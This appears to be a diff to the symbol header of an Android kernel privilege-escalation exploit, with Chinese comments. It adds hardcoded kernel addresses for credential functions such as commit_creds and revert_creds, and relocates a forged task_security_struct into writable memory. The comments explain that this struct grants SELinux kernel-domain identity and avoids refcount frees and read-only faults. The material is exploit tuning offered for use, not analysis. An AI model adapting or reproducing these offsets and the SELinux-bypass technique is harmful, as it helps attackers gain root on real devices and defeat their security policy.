@@ -23,6 +23,7 @@
 /* ---- 文本符号（kallsyms_b.txt） ---- */
 #define UAR_SYM_COMMIT_CREDS            0xffffff80080e0404UL
 #define UAR_SYM_PREPARE_KERNEL_CRED     0xffffff80080e06a4UL
+#define UAR_SYM_REVERT_CREDS            0xffffff80080e0658UL
 
 /* ---- 数据符号（镜像扫描） ---- */
 /* pipe_buf_operations：can_merge@+0=1, confirm/release/steal/get 与
@@ -39,13 +40,12 @@
 #define UAR_SYM_INIT_USER_NS            0xffffff8009a37df0UL
 #define UAR_SYM_INIT_GROUPS             0xffffff8009a38de0UL
 
-/* fake tsec（task_security_struct）：.data 只读语义常量区，
- * 内容 u32[6] = {256, 1, 0, 0, 0, 0} → osid=256, sid=1(SECINITSID_KERNEL)。
- * 选 .data（非 rodata）原因：skb.nf_bridge 与 cred.security 同为 +0x78，
- * skb_release_head_state 尾部 nf_bridge_put() 会对该地址 atomic_dec
- * nf_bridge_info.use（首字段）——osid=256→255 不归零不 kfree，且可写
- * 不触发 rodata fault；sid=1 使后续 SELinux hook 以 kernel domain 通行。 */
-#define UAR_SYM_FAKE_TSEC               0xffffff80093001d4UL
+/* fake tsec（task_security_struct）：位于可写 .data（init_cred 附近），
+ * 内容 u32[0]=8192, u32[1]=1 → skb.nf_bridge 视角 refcount use=8192→8191
+ * （不归零不 kfree），cred.security 视角 sid=1(SECINITSID_KERNEL)。
+ * 注意：原选的 0x...93001d4 在 rodata，nf_bridge_put 写入时触发
+ * "Unable to handle kernel write to read-only memory"，故改用 .data。 */
+#define UAR_SYM_FAKE_TSEC               0xffffff8009a30fa0UL
 
 /* static_usermodehelper_path 字符串 "/system_ext/bin/aee_core_forwarder"
  * （STATIC_USERMODEHELPER=y，仅审计参考，不作利用原语） */
